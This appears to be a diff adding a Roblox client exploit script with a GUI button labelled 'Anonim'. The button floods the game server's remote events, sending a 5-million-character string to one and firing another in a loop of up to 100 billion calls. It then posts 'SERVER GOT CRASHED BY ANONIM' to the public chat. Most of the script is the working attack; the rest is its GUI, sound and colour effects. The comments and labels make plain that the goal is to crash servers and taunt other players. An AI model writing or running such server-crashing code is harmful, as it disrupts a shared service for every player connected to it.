@@ -1,0 +1,138 @@
+local player = game:GetService("Players").LocalPlayer
+local RS = game:GetService("ReplicatedStorage")
+local UIS = game:GetService("UserInputService")
+local gui = Instance.new("ScreenGui")
+gui.Name = "SimpleCrashMenu"
+gui.ResetOnSpawn = false
+gui.Parent = player:WaitForChild("PlayerGui")
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0, 120, 0, 40)
+frame.Position = UDim2.new(1, -140, 0.5, -20)
+frame.BackgroundColor3 = Color3.fromRGB(20, 20, 20)
+frame.BorderSizePixel = 0
+frame.Active = true
+frame.Parent = gui
+
+local corner = Instance.new("UICorner", frame)
+corner.CornerRadius = UDim.new(0, 8)
+
+local stroke = Instance.new("UIStroke", frame)
+stroke.Color = Color3.fromRGB(255, 50, 50)
+stroke.Thickness = 2
+
+local button = Instance.new("TextButton")
+button.Size = UDim2.new(1, -10, 1, -10)
+button.Position = UDim2.new(0, 5, 0, 5)
+button.BackgroundColor3 = Color3.fromRGB(1, 2, 4)
+button.Text = "Anonim"
+button.TextColor3 = Color3.new(1, 1, 1)
+button.Font = Enum.Font.SourceSansBold
+button.TextSize = 18
+button.Parent = frame
+
+local btnCorner = Instance.new("UICorner", button)
+btnCorner.CornerRadius = UDim.new(0, 6)
+local dragging, dragInput, dragStart, startPos
+frame.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+        dragging = true
+        dragStart = input.Position
+        startPos = frame.Position
+        input.Changed:Connect(function()
+            if input.UserInputState == Enum.UserInputState.End then dragging = false end
+        end)
+    end
+end)
+frame.InputChanged:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+        dragInput = input
+    end
+end)
+UIS.InputChanged:Connect(function(input)
+    if input == dragInput and dragging then
+        local delta = input.Position - dragStart
+        frame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+    end
+end)
+button.MouseButton1Click:Connect(function()
+    button.Text = "Fucking"
+    button.BackgroundColor3 = Color3.fromRGB(1, 2, 4)
+    task.spawn(function()
+        local DataEvents = RS:FindFirstChild("DataEvents")
+        
+        if not DataEvents then
+            button.Text = "NO REMOTES"
+            return
+        end
+        local UpdTextures = DataEvents:FindFirstChild("UpdateTexturesChoice")
+        if UpdTextures then
+            pcall(function()
+                UpdTextures:FireServer(string.rep("A", 5e6))
+            end)
+        end
+        local DataRemote = DataEvents:FindFirstChild("DataRemoteEvent")
+        if DataRemote then
+            for i = 1, 100000000000 do
+                DataRemote:FireServer()
+                if i % 1000 == 0 then
+                    task.wait() 
+                end
+            end
+        end
+        button.Text = "GOT FUCKED"
+    end)
+end)
+local TextChatService = game:GetService("TextChatService")
+
+button.MouseButton1Click:Connect(function()
+    button.Text = "Отправка..."
+
+    local channel = TextChatService.TextChannels:FindFirstChild("RBXGeneral")
+
+    if channel then
+        channel:SendAsync("SERVER GOT CRASHED BY ANONIM")
+        button.Text = "Отправлено!"
+    else
+        button.Text = "Чат недоступен"
+    end
+end)
+local sound = Instance.new("Sound")
+sound.SoundId = "rbxassetid://109263303377273"
+sound.Volume = 1
+sound.Parent = button
+
+button.MouseButton1Click:Connect(function()
+    sound:Play()
+end)
+
+-- GALAXY COLOR ANIMATION
+local RunService = game:GetService("RunService")
+
+local buttonGradient = Instance.new("UIGradient")
+buttonGradient.Parent = button
+
+local frameGradient = Instance.new("UIGradient")
+frameGradient.Parent = frame
+
+local hue = 0
+
+RunService.Heartbeat:Connect(function(dt)
+    hue = (hue + dt * 0.12) % 1
+
+    local function galaxyColor(offset)
+        return Color3.fromHSV((hue + offset) % 1, 0.85, 1)
+    end
+
+    local colors = ColorSequence.new({
+        ColorSequenceKeypoint.new(0, galaxyColor(0)),
+        ColorSequenceKeypoint.new(0.25, galaxyColor(0.2)),
+        ColorSequenceKeypoint.new(0.5, galaxyColor(0.4)),
+        ColorSequenceKeypoint.new(0.75, galaxyColor(0.6)),
+        ColorSequenceKeypoint.new(1, galaxyColor(0.8))
+    })
+
+    buttonGradient.Color = colors
+    frameGradient.Color = colors
+
+    stroke.Color = galaxyColor(0.5)
+end)
